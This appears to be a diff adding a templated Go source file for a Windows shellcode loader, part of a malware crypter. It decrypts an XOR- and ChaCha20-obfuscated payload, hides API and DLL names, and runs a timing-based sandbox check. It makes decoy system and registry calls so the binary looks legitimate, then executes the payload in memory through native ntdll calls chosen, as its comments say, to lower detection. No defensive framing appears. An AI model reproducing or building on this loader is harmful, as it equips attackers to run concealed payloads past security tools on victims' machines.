@@ -1,0 +1,232 @@
+package main
+
+import (
+	"syscall"
+	"unsafe"
+{% if crypter_sleep_check %}
+	"time"
+{% endif %}
+	"runtime"
+)
+
+var {{ sym.xk }} = [16]byte{
+	{{ str_xor_key_go }},
+}
+
+func {{ sym.xdec }}(enc []byte) string {
+	out := make([]byte, len(enc))
+	for i, b := range enc {
+		out[i] = b ^ {{ sym.xk }}[i&0xf]
+	}
+	return string(out)
+}
+
+func {{ sym.qr }}(s *[16]uint32, a, b, c, d int) {
+	s[a] += s[b]; s[d] ^= s[a]; s[d] = s[d]<<16 | s[d]>>16
+	s[c] += s[d]; s[b] ^= s[c]; s[b] = s[b]<<12 | s[b]>>20
+	s[a] += s[b]; s[d] ^= s[a]; s[d] = s[d]<<8 | s[d]>>24
+	s[c] += s[d]; s[b] ^= s[c]; s[b] = s[b]<<7 | s[b]>>25
+}
+
+func {{ sym.ccblk }}(key *[32]byte, nonce *[12]byte, ctr uint32) [64]byte {
+	var {{ sym.sx }} = [4]uint32{ {{ sigma_xored | join(', ') }} }
+	var {{ sym.sk2 }} = [4]uint32{ {{ sigma_key | join(', ') }} }
+	sig := [4]uint32{
+		{{ sym.sx }}[0] ^ {{ sym.sk2 }}[0], {{ sym.sx }}[1] ^ {{ sym.sk2 }}[1],
+		{{ sym.sx }}[2] ^ {{ sym.sk2 }}[2], {{ sym.sx }}[3] ^ {{ sym.sk2 }}[3],
+	}
+	var k [8]uint32
+	for i := 0; i < 8; i++ {
+		k[i] = uint32(key[i*4]) | uint32(key[i*4+1])<<8 |
+			uint32(key[i*4+2])<<16 | uint32(key[i*4+3])<<24
+	}
+	var n [3]uint32
+	for i := 0; i < 3; i++ {
+		n[i] = uint32(nonce[i*4]) | uint32(nonce[i*4+1])<<8 |
+			uint32(nonce[i*4+2])<<16 | uint32(nonce[i*4+3])<<24
+	}
+	s := [16]uint32{
+		sig[0], sig[1], sig[2], sig[3],
+		k[0], k[1], k[2], k[3],
+		k[4], k[5], k[6], k[7],
+		ctr, n[0], n[1], n[2],
+	}
+	init := s
+	for i := 0; i < 10; i++ {
+		{{ sym.qr }}(&s, 0, 4, 8, 12); {{ sym.qr }}(&s, 1, 5, 9, 13)
+		{{ sym.qr }}(&s, 2, 6, 10, 14); {{ sym.qr }}(&s, 3, 7, 11, 15)
+		{{ sym.qr }}(&s, 0, 5, 10, 15); {{ sym.qr }}(&s, 1, 6, 11, 12)
+		{{ sym.qr }}(&s, 2, 7, 8, 13); {{ sym.qr }}(&s, 3, 4, 9, 14)
+	}
+	for i := range s { s[i] += init[i] }
+	var out [64]byte
+	for i := 0; i < 16; i++ {
+		out[i*4] = byte(s[i]); out[i*4+1] = byte(s[i] >> 8)
+		out[i*4+2] = byte(s[i] >> 16); out[i*4+3] = byte(s[i] >> 24)
+	}
+	return out
+}
+
+func {{ sym.cc20 }}(key *[32]byte, nonce *[12]byte, ct []byte) []byte {
+	pt := make([]byte, len(ct))
+	for i := 0; i < len(ct); i += 64 {
+		blk := {{ sym.ccblk }}(key, nonce, uint32(i/64))
+		end := i + 64
+		if end > len(ct) {
+			end = len(ct)
+		}
+		for j, b := range ct[i:end] {
+			pt[i+j] = b ^ blk[j]
+		}
+	}
+	return pt
+}
+
+var {{ sym.einv }} = []byte{
+	{{ enc_strings_go.inv_scatter }},
+}
+
+func {{ sym.sdec }}(ne []byte) []byte {
+	inv := make([]byte, 256)
+	for i, b := range {{ sym.einv }} {
+		inv[i] = b ^ {{ sym.xk }}[i&0xf]
+	}
+	out := make([]byte, {{ total_ct_len }})
+	for i := 0; i < {{ total_ct_len }}; i++ {
+		out[i] = inv[ne[i*2]] | (inv[ne[i*2+1]] << 4)
+	}
+	return out
+}
+
+{% for chunk in payload_chunks_go %}
+var {{ sym.cpfx }}{{ loop.index0 }} = []byte{
+	{{ chunk.data_go }},
+}
+var {{ sym.ckpfx }}{{ loop.index0 }} = [8]byte{ {{ chunk.key_go }} }
+{% endfor %}
+
+func {{ sym.asm }}() []byte {
+	ne := make([]byte, {{ total_ne_len }})
+	off := 0
+{% for chunk in payload_chunks_go %}
+	for i, b := range {{ sym.cpfx }}{{ loop.index0 }} {
+		ne[off+i] = b ^ {{ sym.ckpfx }}{{ loop.index0 }}[i&7]
+	}
+	off += {{ chunk.len_raw }}
+{% endfor %}
+	_ = off
+	return ne
+}
+
+var {{ sym.vck }} = []byte{
+	{{ chacha_key_xored_go }},
+}
+var {{ sym.vkm }} = []byte{
+	{{ key_mask_go }},
+}
+var {{ sym.vcn }} = []byte{
+	{{ chacha_nonce_xored_go }},
+}
+var {{ sym.vnm }} = []byte{
+	{{ nonce_mask_go }},
+}
+
+func {{ sym.getkeys }}() (*[32]byte, *[12]byte) {
+	var k [32]byte
+	var n [12]byte
+	for i := range k { k[i] = {{ sym.vck }}[i] ^ {{ sym.vkm }}[i] }
+	for i := range n { n[i] = {{ sym.vcn }}[i] ^ {{ sym.vnm }}[i] }
+	return &k, &n
+}
+
+// XOR-encoded NT/Win32 API and DLL names
+var {{ sym.es_ntdll }}  = []byte{ {{ enc_strings_go.ntdll }} }
+var {{ sym.es_k32 }}    = []byte{ {{ enc_strings_go.kernel32 }} }
+var {{ sym.es_navm }}   = []byte{ {{ enc_strings_go.nt_alloc_vm }} }
+var {{ sym.es_nvpm }}   = []byte{ {{ enc_strings_go.nt_protect_vm }} }
+var {{ sym.es_ncth }}   = []byte{ {{ enc_strings_go.nt_create_thread }} }
+var {{ sym.es_wfso }}   = []byte{ {{ enc_strings_go.wait_for_single }} }
+// fake legit API names for benign-looking imports
+var {{ sym.es_gsi }}    = []byte{ {{ enc_strings_go.get_system_info }} }
+var {{ sym.es_gv }}     = []byte{ {{ enc_strings_go.get_version }} }
+var {{ sym.es_rok }}    = []byte{ {{ enc_strings_go.reg_open_key }} }
+var {{ sym.es_ad32 }}   = []byte{ {{ enc_strings_go.advapi32 }} }
+
+func main() {
+{% if crypter_sleep_check %}
+	_t0 := time.Now()
+	time.Sleep({{ loader_sleep_ms }} * time.Millisecond)
+	if time.Since(_t0) < {{ loader_sleep_ms - 200 }}*time.Millisecond {
+		return
+	}
+{% endif %}
+
+	// Fake legitimate calls — query system/registry before doing anything
+	k32 := syscall.NewLazyDLL({{ sym.xdec }}({{ sym.es_k32 }}))
+	pGSI := k32.NewProc({{ sym.xdec }}({{ sym.es_gsi }}))
+	pGV  := k32.NewProc({{ sym.xdec }}({{ sym.es_gv }}))
+	var _si [{{ si_struct_qwords }}]uint64
+	pGSI.Call(uintptr(unsafe.Pointer(&_si[0])))
+	var _ver uint32
+	_v, _, _ := pGV.Call()
+	_ver = uint32(_v)
+	_ = _ver
+
+	ad32 := syscall.NewLazyDLL({{ sym.xdec }}({{ sym.es_ad32 }}))
+	pROK := ad32.NewProc({{ sym.xdec }}({{ sym.es_rok }}))
+	_subkey := []byte("SOFTWARE\x00")
+	var _hk uintptr
+	pROK.Call(uintptr(0x80000002), uintptr(unsafe.Pointer(&_subkey[0])),
+		0, 0x20019, uintptr(unsafe.Pointer(&_hk)))
+	_ = _hk
+
+	// Decrypt payload
+	ne := {{ sym.asm }}()
+	enc := {{ sym.sdec }}(ne)
+	key, nonce := {{ sym.getkeys }}()
+	pt := {{ sym.cc20 }}(key, nonce, enc)
+
+	// Allocate RW memory via NtAllocateVirtualMemory (ntdll, avoids Win32 VirtualAlloc string)
+	ntdll := syscall.NewLazyDLL({{ sym.xdec }}({{ sym.es_ntdll }}))
+	pNAVM  := ntdll.NewProc({{ sym.xdec }}({{ sym.es_navm }}))
+	pNVPM  := ntdll.NewProc({{ sym.xdec }}({{ sym.es_nvpm }}))
+	pNCTH  := ntdll.NewProc({{ sym.xdec }}({{ sym.es_ncth }}))
+	pWFSO  := k32.NewProc({{ sym.xdec }}({{ sym.es_wfso }}))
+
+	var baseAddr uintptr
+	regionSz := uintptr(len(pt))
+	// NtAllocateVirtualMemory(CurrentProcess=-1, &BaseAddress, ZeroBits, &RegionSize, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE)
+	st, _, _ := pNAVM.Call(^uintptr(0), uintptr(unsafe.Pointer(&baseAddr)), 0,
+		uintptr(unsafe.Pointer(&regionSz)), 0x3000, 0x04)
+	if st != 0 || baseAddr == 0 {
+		return
+	}
+
+	dst := unsafe.Slice((*byte)(unsafe.Pointer(baseAddr)), len(pt))
+	copy(dst, pt)
+	runtime.KeepAlive(pt)
+
+	// NtProtectVirtualMemory(CurrentProcess=-1, &BaseAddress, &RegionSize, PAGE_EXECUTE_READ, &OldProtect)
+	var oldProt uint32
+	pNVPM.Call(^uintptr(0), uintptr(unsafe.Pointer(&baseAddr)),
+		uintptr(unsafe.Pointer(&regionSz)), 0x20, uintptr(unsafe.Pointer(&oldProt)))
+
+	// NtCreateThreadEx — ntdll thread creation, lower detection profile than CreateThread
+	var thHandle uintptr
+	pNCTH.Call(
+		uintptr(unsafe.Pointer(&thHandle)),
+		0x1FFFFF,    // THREAD_ALL_ACCESS
+		0,           // ObjectAttributes = NULL
+		^uintptr(0), // ProcessHandle = CurrentProcess
+		baseAddr,    // StartRoutine
+		0,           // Argument
+		0,           // CreateFlags (run immediately)
+		0, 0, 0, 0,  // ZeroBits, StackSize, MaximumStackSize, AttributeList
+	)
+	if thHandle == 0 {
+		return
+	}
+
+	pWFSO.Call(thHandle, 0xFFFFFFFF)
+	runtime.KeepAlive(dst)
+}
